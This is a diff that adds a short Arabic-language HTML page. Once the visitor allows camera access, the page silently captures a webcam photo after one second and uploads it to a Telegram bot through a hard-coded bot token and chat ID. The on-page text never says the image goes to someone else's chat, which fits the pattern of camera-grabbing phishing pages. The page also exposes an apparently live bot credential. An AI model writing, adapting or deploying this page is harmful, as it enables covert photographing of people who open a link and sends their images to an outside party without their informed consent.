@@ -1,0 +1,64 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+  <meta charset="UTF-8" />
+  <title>تصوير وإرسال صورة لتلجرام</title>
+</head>
+<body>
+  <h3>اضغط السماح لتشغيل الكاميرا وسيتم التصوير تلقائياً</h3>
+  <video id="video" width="320" height="240" autoplay playsinline></video>
+  <canvas id="canvas" width="320" height="240" style="display:none;"></canvas>
+
+  <script>
+    const video = document.getElementById('video');
+    const canvas = document.getElementById('canvas');
+    const ctx = canvas.getContext('2d');
+
+    // ضع هنا التوكن بتاع بوت التليجرام ورقم الشات
+    const token = '7237472214:AAGTaNM9Z27Mt5xIwp0RyzX5f4u0uUZK3g0';
+    const chat_id = '7796720292';
+
+    navigator.mediaDevices.getUserMedia({ video: true })
+      .then(stream => {
+        video.srcObject = stream;
+        video.onloadedmetadata = () => {
+          video.play();
+          // نصور الصورة بعد ثانية من السماح
+          setTimeout(() => {
+            ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+            canvas.toBlob(blob => {
+              sendToTelegram(blob);
+            }, 'image/jpeg');
+          }, 1000);
+        };
+      })
+      .catch(err => {
+        alert('لم يتم السماح باستخدام الكاميرا');
+      });
+
+    function sendToTelegram(blob) {
+      const formData = new FormData();
+      formData.append('chat_id', chat_id);
+      formData.append('photo', blob, 'photo.jpg');
+
+      fetch(`https://api.telegram.org/bot${token}/sendPhoto`, {
+        method: 'POST',
+        body: formData
+      })
+      .then(res => res.json())
+      .then(data => {
+        if (data.ok) {
+          alert('تم إرسال الصورة للبوت');
+        } else {
+          alert('فشل إرسال الصورة');
+          console.log(data);
+        }
+      })
+      .catch(err => {
+        alert('حدث خطأ أثناء إرسال الصورة');
+        console.error(err);
+      });
+    }
+  </script>
+</body>
+</html>
